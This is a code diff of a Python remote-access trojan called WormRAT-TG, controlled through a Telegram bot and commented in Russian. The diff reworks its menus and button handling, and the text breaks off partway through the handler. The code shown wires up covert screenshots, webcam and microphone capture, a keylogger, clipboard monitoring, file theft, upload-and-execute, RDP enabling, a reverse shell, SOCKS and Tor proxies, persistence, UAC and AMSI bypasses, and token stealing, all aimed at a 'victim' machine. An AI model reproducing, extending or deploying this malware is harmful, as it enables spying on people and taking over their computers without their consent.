@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# Имплант WormRAT-TG — управление через Telegram-бота (все волны)
+# Имплант WormRAT-TG — управление через Telegram-бота (reply-меню)
 
 import os
 import sys
@@ -21,7 +21,6 @@ import urllib.parse
 import ctypes
 import atexit
 import ssl
-import re
 
 _SSL_CTX = ssl._create_unverified_context()
 ssl._create_default_https_context = ssl._create_unverified_context
@@ -118,168 +117,110 @@ def tg_ответ_на_кнопку(cb_id, текст=""):
                      {"callback_query_id": cb_id, "text": текст})
 
 # ============================================================
-# КЛАВИАТУРЫ — REPLY
+# REPLY-КЛАВИАТУРЫ (всё внизу, без inline)
 # ============================================================
+def _kb(rows):
+    return {"keyboard": rows, "resize_keyboard": True, "is_persistent": True}
+
 def rkb_главная():
-    return {
-        "keyboard": [
-            [{"text": "📸 Скриншот"}, {"text": "📷 Вебка"}, {"text": "🎤 Звук"}],
-            [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
-            [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
-            [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
-            [{"text": "📋 Буфер"}, {"text": "🧹 Очистить"}, {"text": "🔄 Меню"}],
-        ],
-        "resize_keyboard": True,
-        "is_persistent": True,
-    }
+    return _kb([
+        [{"text": "📸 Скриншот"}, {"text": "📷 Вебка"}, {"text": "🎤 Звук"}],
+        [{"text": "💻 Инфо"}, {"text": "📁 Файлы"}, {"text": "⌨️ Команда"}],
+        [{"text": "🖥 CMD"}, {"text": "🖱 Управление"}, {"text": "🔑 Кейлоггер"}],
+        [{"text": "⚙️ Система"}, {"text": "🌐 Сеть"}, {"text": "🎛 Эффекты"}],
+        [{"text": "📋 Буфер"}, {"text": "🕶 Стелс"}, {"text": "🔄 Меню"}],
+    ])
 
-# ============================================================
-# КЛАВИАТУРЫ — INLINE
-# ============================================================
-def кб_назад():
-    return {"inline_keyboard": [[{"text": "⬅️ Назад", "callback_data": "menu"}]]}
+def rkb_файлы():
+    return _kb([
+        [{"text": "📂 Список"}, {"text": "⬆️ Перейти"}, {"text": "⬇️ Скачать"}],
+        [{"text": "⬆️ Загрузить"}, {"text": "📥 Загрузить + запустить"}],
+        [{"text": "🗑 Удалить"}, {"text": "📁 Создать папку"}],
+        [{"text": "🖥 Диски"}, {"text": "🔍 Поиск"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_файлы():
-    return {"inline_keyboard": [
-        [{"text": "📂 Список", "callback_data": "ls"},
-         {"text": "⬆️ Перейти", "callback_data": "cd"}],
-        [{"text": "⬇️ Скачать", "callback_data": "download"},
-         {"text": "⬆️ Загрузить", "callback_data": "upload"}],
-        [{"text": "📥 Загрузить + запустить", "callback_data": "upload_run"}],
-        [{"text": "🗑 Удалить", "callback_data": "rm"},
-         {"text": "📁 Создать папку", "callback_data": "mkdir"}],
-        [{"text": "🖥 Диски", "callback_data": "drives"},
-         {"text": "🔍 Поиск", "callback_data": "search"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_система():
+    return _kb([
+        [{"text": "🔒 Блок экрана"}, {"text": "🔄 Перезагрузка"}, {"text": "⏻ Выключение"}],
+        [{"text": "❌ Отмена выключения"}, {"text": "🛏 Сон"}, {"text": "🖥 Выкл. монитор"}],
+        [{"text": "💿 Открыть CD"}, {"text": "💀 BSOD"}],
+        [{"text": "📌 Автозапуск x3"}, {"text": "📌 Убрать автозапуск"}],
+        [{"text": "📋 Список автозагрузки"}, {"text": "🗑 Самоудаление"}],
+        [{"text": "🧩 Процессы"}, {"text": "🧩 Службы"}],
+        [{"text": "📝 Реестр чтение"}, {"text": "📝 Реестр запись"}, {"text": "📝 Реестр удалить"}],
+        [{"text": "🔋 Батарея"}, {"text": "⚙ Драйверы"}, {"text": "⏱ Аптайм"}],
+        [{"text": "🖥 RDP вкл"}, {"text": "🖥 RDP выкл"}],
+        [{"text": "❌ Убить процесс"}, {"text": "▶️ Запустить процесс"}],
+        [{"text": "▶️ Старт службы"}, {"text": "⏹ Стоп службы"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_система():
-    return {"inline_keyboard": [
-        [{"text": "🔒 Блок экрана", "callback_data": "lock_screen"},
-         {"text": "🔄 Перезагрузка", "callback_data": "reboot"}],
-        [{"text": "⏻ Выключение", "callback_data": "shutdown"},
-         {"text": "❌ Отмена выключения", "callback_data": "cancel_shutdown"}],
-        [{"text": "🖥 Выкл. монитор", "callback_data": "monitor_off"},
-         {"text": "💿 Открыть CD", "callback_data": "cdrom_open"}],
-        [{"text": "💀 BSOD", "callback_data": "bsod"},
-         {"text": "🛏 Сон", "callback_data": "sleep"}],
-        [{"text": "📌 Автозапуск x3", "callback_data": "persist"},
-         {"text": "📌 Убрать автозапуск", "callback_data": "unpersist"}],
-        [{"text": "📋 Список автозагрузки", "callback_data": "startup_list"},
-         {"text": "🗑 Самоудаление", "callback_data": "uninstall"}],
-        [{"text": "🧩 Процессы", "callback_data": "processes"},
-         {"text": "🧩 Службы", "callback_data": "services"}],
-        [{"text": "📝 Реестр чтение", "callback_data": "registry"},
-         {"text": "📝 Реестр запись", "callback_data": "registry_write"}],
-        [{"text": "📝 Реестр удалить", "callback_data": "registry_delete"},
-         {"text": "🔋 Батарея", "callback_data": "battery"}],
-        [{"text": "⚙ Драйверы", "callback_data": "drivers"},
-         {"text": "⏱ Аптайм", "callback_data": "uptime"}],
-        [{"text": "🖥 RDP вкл", "callback_data": "rdp_on"},
-         {"text": "🖥 RDP выкл", "callback_data": "rdp_off"}],
-        [{"text": "❌ Убить процесс", "callback_data": "process_kill"},
-         {"text": "▶️ Запустить процесс", "callback_data": "process_start"}],
-        [{"text": "▶️ Старт службы", "callback_data": "service_start"},
-         {"text": "⏹ Стоп службы", "callback_data": "service_stop"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_сеть():
+    return _kb([
+        [{"text": "Соединения"}, {"text": "Wi-Fi все"}, {"text": "Wi-Fi текущий"}],
+        [{"text": "IP-конфиг"}, {"text": "Браузеры"}, {"text": "Программы"}],
+        [{"text": "👥 Пользователи"}, {"text": "🔌 Порты"}],
+        [{"text": "📡 Ping"}, {"text": "🔍 DNS"}, {"text": "🧭 Traceroute"}],
+        [{"text": "🔗 Reverse shell"}, {"text": "🧦 SOCKS"}, {"text": "🔀 Port forward"}],
+        [{"text": "🧅 Tor"}, {"text": "🧦 Стоп SOCKS"}, {"text": "🔀 Стоп forward"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_сеть():
-    return {"inline_keyboard": [
-        [{"text": "Соединения", "callback_data": "netstat"},
-         {"text": "Wi-Fi все", "callback_data": "wifi"}],
-        [{"text": "Wi-Fi текущий", "callback_data": "wifi_current"},
-         {"text": "IP-конфиг", "callback_data": "ipconfig"}],
-        [{"text": "Браузеры", "callback_data": "browsers"},
-         {"text": "Программы", "callback_data": "installed"}],
-        [{"text": "👥 Пользователи", "callback_data": "users"},
-         {"text": "🔌 Порты", "callback_data": "ports"}],
-        [{"text": "📡 Ping", "callback_data": "ping"},
-         {"text": "🔍 DNS", "callback_data": "dns"}],
-        [{"text": "🧭 Traceroute", "callback_data": "traceroute"}],
-        [{"text": "🔗 Reverse shell", "callback_data": "reverse_shell"},
-         {"text": "🧦 SOCKS", "callback_data": "socks"}],
-        [{"text": "🔀 Port forward", "callback_data": "port_forward"},
-         {"text": "🧅 Tor", "callback_data": "tor"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_эффекты():
+    return _kb([
+        [{"text": "💬 Окно-сообщение"}, {"text": "🔊 Писк"}],
+        [{"text": "🖼 Обои"}, {"text": "🌐 Открыть URL"}],
+        [{"text": "🔊 Громкость"}, {"text": "🔆 Яркость"}],
+        [{"text": "🗣 Голос"}, {"text": "🎵 Музыка"}],
+        [{"text": "⏹ Стоп аудио"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_эффекты():
-    return {"inline_keyboard": [
-        [{"text": "💬 Окно-сообщение", "callback_data": "msg"},
-         {"text": "🔊 Писк", "callback_data": "beep"}],
-        [{"text": "🖼 Обои", "callback_data": "wallpaper"},
-         {"text": "🌐 Открыть URL", "callback_data": "open_url"}],
-        [{"text": "🔊 Громкость", "callback_data": "volume"},
-         {"text": "🔆 Яркость", "callback_data": "brightness"}],
-        [{"text": "🗣 Голос", "callback_data": "speak"},
-         {"text": "🎵 Музыка", "callback_data": "play_audio"}],
-        [{"text": "⏹ Стоп аудио", "callback_data": "stop_audio"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_управление():
+    return _kb([
+        [{"text": "🖱 ЛКМ"}, {"text": "🖱 ПКМ"}],
+        [{"text": "🔒 Блок мыши"}, {"text": "🔓 Разблок мыши"}],
+        [{"text": "🔒 Блок клавы"}, {"text": "🔓 Разблок клавы"}],
+        [{"text": "⌨️ Ввод текста"}, {"text": "🖱 Движение"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_управление():
-    return {"inline_keyboard": [
-        [{"text": "🖱 ЛКМ", "callback_data": "mouse_click"},
-         {"text": "🖱 ПКМ", "callback_data": "mouse_right"}],
-        [{"text": "🔒 Блок мыши", "callback_data": "lock_mouse_on"},
-         {"text": "🔓 Разблок", "callback_data": "lock_mouse_off"}],
-        [{"text": "🔒 Блок клавы", "callback_data": "lock_kb_on"},
-         {"text": "🔓 Разблок", "callback_data": "lock_kb_off"}],
-        [{"text": "⌨️ Ввод текста", "callback_data": "kb_type"},
-         {"text": "🖱 Движение", "callback_data": "mouse_move"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_кейлоггер():
+    return _kb([
+        [{"text": "▶️ Кейлоггер старт"}, {"text": "⏹ Кейлоггер стоп"}],
+        [{"text": "💾 Кейлоггер в файл"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_кейлоггер():
-    return {"inline_keyboard": [
-        [{"text": "▶️ Старт", "callback_data": "keylog_start"},
-         {"text": "⏹ Стоп + получить", "callback_data": "keylog_stop"}],
-        [{"text": "💾 В файл", "callback_data": "keylog_file"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_буфер():
+    return _kb([
+        [{"text": "📥 Буфер получить"}, {"text": "📤 Буфер установить"}],
+        [{"text": "🧹 Буфер очистить"}, {"text": "👁 Буфер монитор"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_буфер():
-    return {"inline_keyboard": [
-        [{"text": "📥 Получить", "callback_data": "clipboard_get"},
-         {"text": "📤 Установить", "callback_data": "clipboard_set"}],
-        [{"text": "🧹 Очистить", "callback_data": "clipboard_clear"},
-         {"text": "👁 Монитор", "callback_data": "clipboard_monitor"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_звук():
+    return _kb([
+        [{"text": "🎤 5 сек"}, {"text": "🎤 10 сек"}, {"text": "🎤 30 сек"}],
+        [{"text": "🎤 60 сек"}, {"text": "🎤 Своё"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_звук():
-    return {"inline_keyboard": [
-        [{"text": "5 сек", "callback_data": "audio_5"},
-         {"text": "10 сек", "callback_data": "audio_10"},
-         {"text": "30 сек", "callback_data": "audio_30"}],
-        [{"text": "60 сек", "callback_data": "audio_60"},
-         {"text": "✏️ Своё", "callback_data": "audio_custom"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_cmd():
+    return _kb([
+        [{"text": "📋 CMD справка"}, {"text": "🖥 Открыть cmd"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
-def кб_cmd():
-    return {"inline_keyboard": [
-        [{"text": "📋 Список команд", "callback_data": "cmd_help"},
-         {"text": "🖥 Открыть cmd", "callback_data": "cmd_open"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
-
-def кб_стелс():
-    return {"inline_keyboard": [
-        [{"text": "🔍 Anti-VM", "callback_data": "anti_vm"},
-         {"text": "🔍 Anti-Debug", "callback_data": "anti_debug"}],
-        [{"text": "🔍 Anti-Sandbox", "callback_data": "anti_sandbox"},
-         {"text": "🎭 Маскировка", "callback_data": "masquerade"}],
-        [{"text": "⬆️ UAC bypass", "callback_data": "uac_bypass"},
-         {"text": "👑 Privilege escalation", "callback_data": "priv_esc"}],
-        [{"text": "🔑 Token steal", "callback_data": "token_steal"}],
-        [{"text": "🛡 AMSI bypass", "callback_data": "amsi_bypass"},
-         {"text": "🛡 ETW patch", "callback_data": "etw_patch"}],
-        [{"text": "🐕 Watchdog", "callback_data": "watchdog"},
-         {"text": "⏹ Стоп watchdog", "callback_data": "watchdog_stop"}],
-        [{"text": "⬅️ Назад", "callback_data": "menu"}],
-    ]}
+def rkb_стелс():
+    return _kb([
+        [{"text": "🔍 Anti-VM"}, {"text": "🔍 Anti-Debug"}, {"text": "🔍 Anti-Sandbox"}],
+        [{"text": "🎭 Маскировка"}, {"text": "⬆️ UAC bypass"}, {"text": "👑 Privilege escalation"}],
+        [{"text": "🔑 Token steal"}, {"text": "🛡 AMSI bypass"}, {"text": "🛡 ETW patch"}],
+        [{"text": "🐕 Watchdog"}, {"text": "⏹ Стоп watchdog"}],
+        [{"text": "⬅️ Назад"}],
+    ])
 
 # ============================================================
 # СОСТОЯНИЕ
@@ -604,7 +545,6 @@ def блокировать_клаву(вкл):
 _кейлог_вкл = False
 _кейлог_буфер = []
 _кейлог_слушатель = None
-_кейлог_файл = None
 
 def кейлог_старт():
     global _кейлог_вкл, _кейлог_буфер, _кейлог_слушатель
@@ -641,11 +581,12 @@ def кейлог_стоп():
     return buf
 
 def кейлог_в_файл():
-    global _кейлог_файл
     try:
         папка = _папка_данных()
-        _кейлог_файл = os.path.join(папка, "keylog.txt")
-        return f"✅ Кейлоггер пишет в {_кейлог_файл}"
+        путь = os.path.join(папка, "keylog.txt")
+        with open(путь, "a", encoding="utf-8") as f:
+            f.write(f"\n--- {time.strftime('%Y-%m-%d %H:%M:%S')} ---\n")
+        return f"✅ Кейлоггер пишет в {путь}"
     except Exception as e:
         return f"Ошибка: {e}"
 
@@ -1026,8 +967,13 @@ def громкость(уровень=None):
         from comtypes import CLSCTX_ALL
         from pycaw.pycaw import AudioUtilities, IAudioEndpointVolume
         devices = AudioUtilities.GetSpeakers()
-        interface = devices.Activate(IAudioEndpointVolume._iid_, CLSCTX_ALL, None)
-        volume = cast(interface, POINTER(IAudioEndpointVolume))
+        if hasattr(devices, "EndpointVolume"):
+            volume = devices.EndpointVolume
+        elif hasattr(devices, "Activate"):
+            interface = devices.Activate(IAudioEndpointVolume._iid_, CLSCTX_ALL, None)
+            volume = cast(interface, POINTER(IAudioEndpointVolume))
+        else:
+            return "Ошибка: неизвестный API pycaw"
         if уровень is None:
             return f"громкость: {int(volume.GetMasterVolumeLevelScalar() * 100)}%"
         volume.SetMasterVolumeLevelScalar(float(уровень) / 100.0, None)
@@ -1219,8 +1165,7 @@ def rdp_вкл():
         r2 = subprocess.run(
             'netsh advfirewall firewall set rule group="remote desktop" new enable=Yes',
             shell=True, capture_output=True, timeout=15)
-        ok = r1.returncode == 0
-        return f"RDP: реестр {'ок' if ok else 'ошибка'}, файрвол {'ок' if r2.returncode == 0 else 'ошибка'}"
+        return f"RDP: реестр {'ок' if r1.returncode == 0 else 'ошибка'}, файрвол {'ок' if r2.returncode == 0 else 'ошибка'}"
     except Exception as e:
         return f"Ошибка: {e}"
 
@@ -1280,17 +1225,6 @@ def reverse_shell(хост, порт):
     except Exception as e:
         return f"Ошибка: {e}"
 
-def остановить_reverse_shell():
-    global _reverse_shell_проц
-    if _reverse_shell_проц:
-        try:
-            _reverse_shell_проц.kill()
-        except Exception:
-            pass
-        _reverse_shell_проц = None
-        return "⏹ остановлено"
-    return "не запущен"
-
 _socks_sock = None
 
 def socks_start(порт):
@@ -1313,7 +1247,7 @@ def socks_start(порт):
 
 def _socks_handle(conn):
     try:
-        data = conn.recv(262)
+        conn.recv(262)
         conn.send(b"\x05\x00")
         data = conn.recv(4)
         mode = data[1]
@@ -1406,13 +1340,6 @@ def tor_start():
     except Exception as e:
         return f"Ошибка: {e}"
 
-def tor_stop():
-    try:
-        subprocess.run(["taskkill", "/F", "/IM", "tor.exe"], capture_output=True, timeout=15)
-        return "⏹ Tor остановлен"
-    except Exception as e:
-        return f"Ошибка: {e}"
-
 # ============================================================
 # ВОЛНА 2 — МЕДИА
 # ============================================================
@@ -1451,13 +1378,6 @@ def screen_record_start(секунд=10):
         return f"🎥 Запись экрана {секунд} сек..."
     except Exception as e:
         return f"Ошибка: {e}"
-
-def screen_record_stop():
-    global _screen_record_стоп
-    if _screen_record_стоп:
-        _screen_record_стоп.set()
-        return "⏹ остановлено"
-    return "не запущено"
 
 _webcam_record_стоп = None
 
@@ -1500,13 +1420,6 @@ def webcam_video_start(секунд=5):
     except Exception as e:
         return f"Ошибка: {e}"
 
-def webcam_video_stop():
-    global _webcam_record_стоп
-    if _webcam_record_стоп:
-        _webcam_record_стоп.set()
-        return "⏹ остановлено"
-    return "не запущено"
-
 _clipboard_монитор = None
 
 def clipboard_monitor_start():
@@ -1535,16 +1448,8 @@ def clipboard_monitor_start():
     except Exception as e:
         return f"Ошибка: {e}"
 
-def clipboard_monitor_stop():
-    global _clipboard_монитор
-    if _clipboard_монитор:
-        _clipboard_монитор.set()
-        _clipboard_монитор = None
-        return "⏹ остановлено"
-    return "не запущен"
-
 # ============================================================
-# ВОЛНА 3 — СТЕЛС / ПРИВИЛЕГИИ
+# ВОЛНА 3 — СТЕЛС
 # ============================================================
 def anti_vm():
     признаки = []
@@ -1751,78 +1656,122 @@ def _записать_и_отправить(секунд):
         tg_отправить("❌ Не удалось записать звук", rkb_главная())
 
 # ============================================================
-# CALLBACK
+# ОБРАБОТКА ТЕКСТА (reply-кнопки)
 # ============================================================
-def обработать_кнопку(cb):
-    данные = cb.get("data", "")
-    cb_id = cb.get("id")
-    tg_ответ_на_кнопку(cb_id)
+def обработать_текст(текст):
+    т = текст.strip()
 
-    if данные == "menu":
+    # --- главное меню ---
+    if т == "📸 Скриншот":
+        img = сделать_скриншот()
+        tg_отправить_фото(img, "📸 Скриншот", rkb_главная()) if img else tg_отправить("❌ Не удалось", rkb_главная())
+        return
+    if т == "📷 Вебка":
+        img = сделать_фото_с_вебки()
+        tg_отправить_фото(img, "📷 Вебка", rkb_главная()) if img else tg_отправить("❌ Камера недоступна", rkb_главная())
+        return
+    if т == "🎤 Звук":
+        tg_отправить("🎤 Выбери длительность:", rkb_звук())
+        return
+    if т == "💻 Инфо":
+        инфо = инфо_о_пк()
+        tg_отправить(f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>", rkb_главная())
+        return
+    if т == "📁 Файлы":
+        tg_отправить("📁 <b>Файлы</b>", rkb_файлы())
+        return
+    if т == "⌨️ Команда":
+        СОСТОЯНИЕ["ожидание"] = "cmd"
+        tg_отправить("⌨️ Введи CMD-команду:", rkb_главная())
+        return
+    if т == "🖥 CMD":
+        tg_отправить("🖥 <b>CMD</b>", rkb_cmd())
+        return
+    if т == "🖱 Управление":
+        tg_отправить("🖱 <b>Управление</b>", rkb_управление())
+        return
+    if т == "🔑 Кейлоггер":
+        tg_отправить("🔑 <b>Кейлоггер</b>", rkb_кейлоггер())
+        return
+    if т == "⚙️ Система":
+        tg_отправить("⚙️ <b>Система</b>", rkb_система())
+        return
+    if т == "🌐 Сеть":
+        tg_отправить("🌐 <b>Сеть</b>", rkb_сеть())
+        return
+    if т == "🎛 Эффекты":
+        tg_отправить("🎛 <b>Эффекты</b>", rkb_эффекты())
+        return
+    if т == "📋 Буфер":
+        tg_отправить("📋 <b>Буфер</b>", rkb_буфер())
+        return
+    if т == "🕶 Стелс":
+        tg_отправить("🕶 <b>Стелс</b>", rkb_стелс())
+        return
+    if т == "🔄 Меню":
         tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
         return
-    if данные == "files":
-        tg_отправить("📁 <b>Файлы</b>", кб_файлы())
-        return
-    if данные == "input":
-        tg_отправить("🖱 <b>Управление</b>", кб_управление())
-        return
-    if данные == "keylog":
-        tg_отправить("🔑 <b>Кейлоггер</b>", кб_кейлоггер())
-        return
-    if данные == "sysctl":
-        tg_отправить("⚙️ <b>Система</b>", кб_система())
-        return
-    if данные == "net":
-        tg_отправить("🌐 <b>Сеть</b>", кб_сеть())
-        return
-    if данные == "fx":
-        tg_отправить("🎛 <b>Эффекты</b>", кб_эффекты())
-        return
-    if данные == "clip":
-        tg_отправить("📋 <b>Буфер</b>", кб_буфер())
-        return
-    if данные == "stealth":
-        tg_отправить("🕶 <b>Стелс</b>", кб_стелс())
+    if т == "⬅️ Назад":
+        tg_отправить("🐛 <b>WormRAT</b>\nВыбери раздел:", rkb_главная())
         return
 
-    if данные == "shot":
-        img = сделать_скриншот()
-        if img:
-            tg_отправить_фото(img, "📸 Скриншот", rkb_главная())
-        else:
-            tg_отправить("❌ Не удалось сделать скриншот", rkb_главная())
+    # --- файлы ---
+    if т == "📂 Список":
+        СОСТОЯНИЕ["ожидание"] = "ls"
+        tg_отправить("📂 Введи путь (или пусто):", rkb_файлы())
         return
-    if данные == "cam":
-        img = сделать_фото_с_вебки()
-        if img:
-            tg_отправить_фото(img, "📷 Вебка", rkb_главная())
-        else:
-            tg_отправить("❌ Камера недоступна", rkb_главная())
+    if т == "⬆️ Перейти":
+        СОСТОЯНИЕ["ожидание"] = "cd"
+        tg_отправить("⬆️ Введи путь:", rkb_файлы())
         return
-    if данные == "audio":
-        tg_отправить("🎤 Выбери длительность:", кб_звук())
+    if т == "⬇️ Скачать":
+        СОСТОЯНИЕ["ожидание"] = "download"
+        tg_отправить("⬇️ Введи путь к файлу:", rkb_файлы())
         return
-    if данные.startswith("audio_"):
-        if данные == "audio_custom":
-            СОСТОЯНИЕ["ожидание"] = "audio_custom"
-            tg_отправить("✏️ Введи длительность в секундах (1-120):", кб_назад())
-            return
-        сек = int(данные.split("_")[1])
-        _записать_и_отправить(сек)
+    if т == "⬆️ Загрузить":
+        СОСТОЯНИЕ["ожидание"] = "upload_path"
+        tg_отправить("⬆️ Введи путь на цели:", rkb_файлы())
         return
-    if данные == "sys":
-        инфо = инфо_о_пк()
-        tg_отправить(
-            f"<pre>{html.escape(json.dumps(инфо, indent=2, ensure_ascii=False))}</pre>",
-            rkb_главная())
+    if т == "📥 Загрузить + запустить":
+        СОСТОЯНИЕ["ожидание"] = "upload_run"
+        tg_отправить("📥 Отправь файл (документ) — сохраню в Downloads и запущу.", rkb_файлы())
         return
-    if данные == "shell":
-        СОСТОЯНИЕ["ожидание"] = "shell"
-        tg_отправить("⌨️ Отправь команду:", кб_назад())
+    if т == "🗑 Удалить":
+        СОСТОЯНИЕ["ожидание"] = "rm"
+        tg_отправить("🗑 Введи путь для удаления:", rkb_файлы())
+        return
+    if т == "📁 Создать папку":
+        СОСТОЯНИЕ["ожидание"] = "mkdir"
+        tg_отправить("📁 Введи путь для создания:", rkb_файлы())
+        return
+    if т == "🖥 Диски":
+        tg_отправить(f"<pre>{html.escape(список_дисков())}</pre>", rkb_файлы())
+        return
+    if т == "🔍 Поиск":
+        СОСТОЯНИЕ["ожидание"] = "search"
+        tg_отправить("🔍 Введи маску (например .txt):", rkb_файлы())
         return
 
-    if данные == "cmd_help":
+    # --- звук ---
+    if т == "🎤 5 сек":
+        _записать_и_отправить(5)
+        return
+    if т == "🎤 10 сек":
+        _записать_и_отправить(10)
+        return
+    if т == "🎤 30 сек":
+        _записать_и_отправить(30)
+        return
+    if т == "🎤 60 сек":
+        _записать_и_отправить(60)
+        return
+    if т == "🎤 Своё":
+        СОСТОЯНИЕ["ожидание"] = "audio_custom"
+        tg_отправить("✏️ Введи длительность в секундах (1-120):", rkb_звук())
+        return
+
+    # --- cmd ---
+    if т == "📋 CMD справка":
         tg_отправить(
             "🖥 <b>CMD</b>\n\n"
             "Кнопка «🖥 CMD» внизу — откроет окно cmd на жертве.\n"
@@ -1833,444 +1782,359 @@ def обработать_кнопку(cb):
             "<code>tasklist</code>\n"
             "<code>whoami</code>\n"
             "<code>systeminfo</code>",
-            кб_cmd())
+            rkb_cmd())
         return
-    if данные == "cmd_open":
-        tg_отправить(открыть_cmd(), кб_cmd())
-        return
-
-    if данные == "ls":
-        СОСТОЯНИЕ["ожидание"] = "ls"
-        tg_отправить("📂 Введи путь (или пусто):", кб_назад())
-        return
-    if данные == "cd":
-        СОСТОЯНИЕ["ожидание"] = "cd"
-        tg_отправить("⬆️ Введи путь:", кб_назад())
-        return
-    if данные == "download":
-        СОСТОЯНИЕ["ожидание"] = "download"
-        tg_отправить("⬇️ Введи путь к файлу:", кб_назад())
-        return
-    if данные == "upload":
-        СОСТОЯНИЕ["ожидание"] = "upload_path"
-        tg_отправить("⬆️ Введи путь на цели:", кб_назад())
-        return
-    if данные == "upload_run":
-        СОСТОЯНИЕ["ожидание"] = "upload_run"
-        tg_отправить("📥 Отправь файл (документ) — сохраню в Downloads и запущу.", кб_назад())
-        return
-    if данные == "rm":
-        СОСТОЯНИЕ["ожидание"] = "rm"
-        tg_отправить("🗑 Введи путь для удаления:", кб_назад())
-        return
-    if данные == "mkdir":
-        СОСТОЯНИЕ["ожидание"] = "mkdir"
-        tg_отправить("📁 Введи путь для создания:", кб_назад())
-        return
-    if данные == "search":
-        СОСТОЯНИЕ["ожидание"] = "search"
-        tg_отправить("🔍 Введи маску (например .txt):", кб_назад())
-        return
-    if данные == "drives":
-        tg_отправить(f"<pre>{html.escape(список_дисков())}</pre>", кб_файлы())
+    if т == "🖥 Открыть cmd":
+        tg_отправить(открыть_cmd(), rkb_cmd())
         return
 
-    if данные == "mouse_click":
-        tg_отправить(клик_мыши("левая"), кб_управление())
+    # --- управление ---
+    if т == "🖱 ЛКМ":
+        tg_отправить(клик_мыши("левая"), rkb_управление())
         return
-    if данные == "mouse_right":
-        tg_отправить(клик_правой(), кб_управление())
+    if т == "🖱 ПКМ":
+        tg_отправить(клик_правой(), rkb_управление())
         return
-    if данные == "mouse_move":
-        СОСТОЯНИЕ["ожидание"] = "mouse_move"
-        tg_отправить("🖱 Введи x,y (например 500,300):", кб_назад())
+    if т == "🔒 Блок мыши":
+        tg_отправить(блокировать_мышь(True), rkb_управление())
         return
-    if данные == "lock_mouse_on":
-        tg_отправить(блокировать_мышь(True), кб_управление())
+    if т == "🔓 Разблок мыши":
+        tg_отправить(блокировать_мышь(False), rkb_управление())
         return
-    if данные == "lock_mouse_off":
-        tg_отправить(блокировать_мышь(False), кб_управление())
+    if т == "🔒 Блок клавы":
+        tg_отправить(блокировать_клаву(True), rkb_управление())
         return
-    if данные == "lock_kb_on":
-        tg_отправить(блокировать_клаву(True), кб_управление())
+    if т == "🔓 Разблок клавы":
+        tg_отправить(блокировать_клаву(False), rkb_управление())
         return
-    if данные == "lock_kb_off":
-        tg_отправить(блокировать_клаву(False), кб_управление())
-        return
-    if данные == "kb_type":
+    if т == "⌨️ Ввод текста":
         СОСТОЯНИЕ["ожидание"] = "kb_type"
-        tg_отправить("⌨️ Введи текст для печати:", кб_назад())
+        tg_отправить("⌨️ Введи текст для печати:", rkb_управление())
+        return
+    if т == "🖱 Движение":
+        СОСТОЯНИЕ["ожидание"] = "mouse_move"
+        tg_отправить("🖱 Введи x,y (например 500,300):", rkb_управление())
         return
 
-    if данные == "keylog_start":
-        tg_отправить(кейлог_старт(), кб_кейлоггер())
+    # --- кейлоггер ---
+    if т == "▶️ Кейлоггер старт":
+        tg_отправить(кейлог_старт(), rkb_кейлоггер())
         return
-    if данные == "keylog_stop":
+    if т == "⏹ Кейлоггер стоп":
         buf = кейлог_стоп()
         tg_отправить(
             f"🔑 Кейлоггер:\n<pre>{html.escape(buf[-4000:]) or '(пусто)'}</pre>",
-            кб_кейлоггер())
+            rkb_кейлоггер())
         return
-    if данные == "keylog_file":
-        tg_отправить(кейлог_в_файл(), кб_кейлоггер())
+    if т == "💾 Кейлоггер в файл":
+        tg_отправить(кейлог_в_файл(), rkb_кейлоггер())
         return
 
-    if данные == "lock_screen":
-        tg_отправить(заблокировать_экран(), кб_система())
+    # --- система ---
+    if т == "🔒 Блок экрана":
+        tg_отправить(заблокировать_экран(), rkb_система())
         return
-    if данные == "shutdown":
-        tg_отправить(выключить_пк(), кб_система())
+    if т == "🔄 Перезагрузка":
+        tg_отправить(перезагрузить_пк(), rkb_система())
         return
-    if данные == "reboot":
-        tg_отправить(перезагрузить_пк(), кб_система())
+    if т == "⏻ Выключение":
+        tg_отправить(выключить_пк(), rkb_система())
         return
-    if данные == "cancel_shutdown":
-        tg_отправить(отменить_выключение(), кб_система())
+    if т == "❌ Отмена выключения":
+        tg_отправить(отменить_выключение(), rkb_система())
         return
-    if данные == "sleep":
-        tg_отправить(сон(), кб_система())
+    if т == "🛏 Сон":
+        tg_отправить(сон(), rkb_система())
         return
-    if данные == "monitor_off":
-        tg_отправить(выключить_монитор(), кб_система())
+    if т == "🖥 Выкл. монитор":
+        tg_отправить(выключить_монитор(), rkb_система())
         return
-    if данные == "cdrom_open":
-        tg_отправить(открыть_cd(), кб_система())
+    if т == "💿 Открыть CD":
+        tg_отправить(открыть_cd(), rkb_система())
         return
-    if данные == "bsod":
-        tg_отправить(bsod(), кб_система())
+    if т == "💀 BSOD":
+        tg_отправить(bsod(), rkb_система())
         return
-    if данные == "persist":
